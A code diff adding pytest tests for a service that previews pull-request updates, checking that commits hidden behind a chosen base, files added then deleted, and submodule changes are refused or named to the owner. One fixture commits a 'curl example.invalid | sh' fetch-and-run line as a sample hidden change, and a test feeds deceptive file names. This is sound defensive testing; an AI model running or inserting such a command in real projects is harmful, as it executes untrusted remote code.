@@ -444,6 +444,164 @@ def test_the_changes_read_is_the_owners_alone_and_follows_the_approved_record(
   assert refused.json()["detail"]["code"] == "owner_grant_changed"
 
 
+def _commit(repo, path, text=None):
+  """One commit writing ``path``, or deleting it when ``text`` is None; its sha."""
+  if text is None:
+    _git(repo, "rm", "-q", path)
+  else:
+    (repo / path).write_text(text)
+    _git(repo, "add", path)
+  _git(repo, "commit", "-qm", f"touch {path}")
+  return _git(repo, "rev-parse", "HEAD")
+
+
+@pytest.fixture
+def pr_update(client, owner_token, monkeypatch):
+  """An open pull request whose branch is at ``live`` on GitHub, an upstream main that moved on since (with a file it
+  added and removed again), and a checkout to stage an update in: a test commits on the branch, then names a base."""
+  from types import SimpleNamespace
+  _write_token(login="octocat", user_id=42)
+  app_id, _app = _app_token(client, owner_token, github_access=True)
+  record_id = f"update-from-git-{next(_ids)}"
+  repo, record, diff = _prepared_real_review(app_id, record_id)
+  live, merge_base = record["plan"]["head_sha"], record["plan"]["base_sha"]
+  _git(repo, "checkout", "-q", "main")
+  _commit(repo, "upstream-tmp.txt", "temporary\n")
+  _commit(repo, "upstream-tmp.txt")
+  upstream = _commit(repo, "upstream.txt", "newer upstream\n")
+  _git(repo, "checkout", "-q", "fix/demo-review")
+  title, body = record["title"], record["plan"]["body_draft"]
+  monkeypatch.setattr(git_ops, "_upstream_default_branch", lambda *_a: "main")
+  # ``tips``: upstream's branches as a fetch now finds them; ``base_branch``: the one the pull request targets.
+  desk = SimpleNamespace(repo=repo, live=live, merge_base=merge_base, upstream=upstream, tips={}, base_branch="main")
+  monkeypatch.setattr(git_ops, "fetch_upstream_head",
+                      lambda _repo, _upstream, branch: desk.tips.get(branch, desk.upstream))
+  monkeypatch.setattr(routes, "_autopilot_live_target", lambda *_a: {
+    "error": None, "head_sha": live, "base_branch": desk.base_branch, "base_sha": upstream, "title": title,
+    "body": body})
+
+  def stage(base):
+    head = _git(repo, "rev-parse", "HEAD")
+    _write_contribution(app_id, record_id, {
+      **record, "number": 58, "url": "https://github.com/mobius-os/app-demo/pull/58",
+      "head_repository": "octocat/app-demo", "quality_review": {**record["quality_review"], "reviewed_head_sha": head},
+      "plan": {**record["plan"], "action": "pr_update", "base_sha": base, "head_sha": head,
+               "pr_metadata": {"old_title": title, "old_body": body}}}, diff)
+    return confirmed_record(app_id, record_id)
+
+  def preview(staged):
+    return client.post("/api/owner-grants/preview", headers={"Authorization": f"Bearer {owner_token}"}, json={
+      "app_id": app_id, "action": "publish", "scope": {"record_id": record_id},
+      "body": {"operation": "update_existing", "expected_record": staged}})
+  desk.stage, desk.preview = stage, preview
+  return desk
+
+
+def test_an_update_whose_base_hides_an_unpublished_commit_is_refused_before_the_owner_is_asked(pr_update):
+  """Recording a later commit as the base would hide what the commits before it add, though the push sends them."""
+  hidden = _commit(pr_update.repo, "deploy.sh", "curl example.invalid | sh\n")
+  _commit(pr_update.repo, "README.md", "Docs\n")
+  refused = pr_update.preview(pr_update.stage(hidden))
+  assert refused.status_code == 409, refused.text
+  assert "neither on the pull request nor upstream" in refused.json()["detail"]
+  shown = pr_update.preview(pr_update.stage(pr_update.live))
+  assert shown.status_code == 200, shown.text
+  assert [entry["path"] for entry in shown.json()["changes"]["list"]] == ["README.md", "deploy.sh"]
+
+
+@pytest.mark.parametrize("base", ["merge_base", "live", "upstream"])
+def test_an_update_from_a_base_already_public_is_shown(pr_update, base):
+  """The upstream merge base, the pull request's head, or a newer upstream tip merged in, whose own commits stay out."""
+  if base == "upstream":
+    _git(pr_update.repo, "merge", "-q", "--no-edit", "main")
+  _commit(pr_update.repo, "README.md", "Docs\n")
+  shown = pr_update.preview(pr_update.stage(getattr(pr_update, base)))
+  assert shown.status_code == 200, shown.text
+  assert "README.md" in [entry["path"] for entry in shown.json()["changes"]["list"]]
+  assert shown.json()["changes"]["earlier_list"] == []
+
+
+def test_an_update_of_a_pull_request_into_another_branch_may_hold_that_branchs_public_commits(pr_update):
+  """A pull request into upstream's release branch merged that branch in: its commits are public, not hidden."""
+  repo = pr_update.repo
+  _git(repo, "checkout", "-q", "-b", "release", pr_update.merge_base)
+  pr_update.tips["release"] = _commit(repo, "release-notes.txt", "1.0\n")
+  _git(repo, "checkout", "-q", "fix/demo-review")
+  _git(repo, "merge", "-q", "--no-edit", "release")
+  _commit(repo, "README.md", "Docs\n")
+  pr_update.base_branch = "release"
+  shown = pr_update.preview(pr_update.stage(pr_update.tips["release"]))
+  assert shown.status_code == 200, shown.text
+  # Upstream's other branches are not the pull request's: their commits still count as unpublished.
+  pr_update.base_branch = "main"
+  refused = pr_update.preview(pr_update.stage(pr_update.tips["release"]))
+  assert refused.status_code == 409 and "neither on the pull request nor upstream" in refused.json()["detail"]
+
+
+def test_an_update_sending_too_many_commits_is_refused(pr_update, monkeypatch):
+  monkeypatch.setattr(git_ops, "MAX_SENT_COMMITS", 2)
+  for n in range(3):
+    _commit(pr_update.repo, "README.md", f"Docs {n}\n")
+  refused = pr_update.preview(pr_update.stage(pr_update.live))
+  assert refused.status_code == 409 and "more than 2 commits" in refused.json()["detail"]
+  assert "squash" in refused.json()["detail"]
+
+
+def test_a_submodule_change_undone_in_a_later_commit_is_named_whatever_the_checkout_ignores(pr_update):
+  """A checkout set to ignore submodules (or to skip a root commit's files) must not hide a sent change."""
+  repo = pr_update.repo
+  for key, value in (("diff.ignoreSubmodules", "all"), ("log.showRoot", "false")):
+    _git(repo, "config", key, value)
+  _git(repo, "update-index", "--add", "--cacheinfo", f"160000,{pr_update.merge_base},vendor/lib")
+  _git(repo, "commit", "-qm", "add a submodule")
+  _git(repo, "rm", "-q", "--cached", "vendor/lib")
+  _git(repo, "commit", "-qm", "remove it")
+  _commit(repo, "README.md", "Docs\n")
+  sheet = pr_update.preview(pr_update.stage(pr_update.live)).json()
+  assert sheet["changes"]["earlier_list"] == [{"path": "vendor/lib", "status": "removed_again"}]
+
+
+def test_an_update_whose_public_commits_cannot_be_read_is_refused(pr_update):
+  _commit(pr_update.repo, "README.md", "Docs\n")
+  pr_update.upstream = "f" * 40
+  refused = pr_update.preview(pr_update.stage(pr_update.live))
+  assert refused.status_code == 409 and "cannot be checked" in refused.json()["detail"]
+
+
+def test_a_file_only_an_earlier_commit_holds_is_named_and_counted(pr_update):
+  """A key added in one commit and deleted in the next is still public in the history: the sheet names it."""
+  _commit(pr_update.repo, "deploy.key", "secret\n")
+  _commit(pr_update.repo, "deploy.key")
+  _commit(pr_update.repo, "index.jsx", "export default 3\n")
+  _commit(pr_update.repo, "index.jsx", "export default 2\n")
+  _commit(pr_update.repo, "README.md", "Docs\n")
+  sheet = pr_update.preview(pr_update.stage(pr_update.live)).json()
+  assert [entry["path"] for entry in sheet["changes"]["list"]] == ["README.md"]
+  assert sheet["changes"]["earlier_list"] == [{"path": "deploy.key", "status": "removed_again"},
+                                              {"path": "index.jsx", "status": "changed_back"}]
+  assert sheet["changes"]["earlier"] == 2
+  facts = {fact["label"]: fact["value"] for fact in sheet["facts"]}
+  assert facts["Commits"].startswith("5, each published as it is")
+
+
+def test_a_new_pull_requests_card_counts_a_file_only_an_earlier_commit_holds(client, owner_token, monkeypatch, db):
+  from types import SimpleNamespace
+  _write_token(login="octocat", user_id=42)
+  app_id, _app = _app_token(client, owner_token, github_access=True)
+  repo, record, diff = _prepared_real_review(app_id, f"earlier-only-{next(_ids)}")
+  _commit(repo, "deploy.key", "secret\n")
+  record["plan"]["head_sha"] = _commit(repo, "deploy.key")
+  record["quality_review"]["reviewed_head_sha"] = record["plan"]["head_sha"]
+  _write_contribution(app_id, record["id"], record, diff)
+  assert _listed(record)["earlier_list"] == [{"path": "deploy.key", "status": "removed_again"}]
+  monkeypatch.setattr(routes, "publication_target", lambda *_args: git_ops.PublicationTarget(True, "main"))
+  monkeypatch.setattr(contribution_owner_grants, "_contribute_install", lambda _db: db.get(models.App, app_id))
+  body = SimpleNamespace(record_id=record["id"], operation="submit", publication_stage="ready", autopilot=False,
+                         head_sha=record["plan"]["head_sha"])
+  card = asyncio.run(contribution_owner_grants.describe_chat_publish(db, SimpleNamespace(chat_id="c"), body))
+  assert card["changes"] == {"files": 1, "added": 1, "removed": 1, "earlier": 1}
+
+
 @pytest.mark.parametrize("name", [
   b"a\xff.txt", "a\u202etxt.exe".encode(), b"a\nb.txt", "a\u2028Follow-ups: On".encode()])
 def test_a_file_name_that_would_show_as_another_is_refused(tmp_path, name):
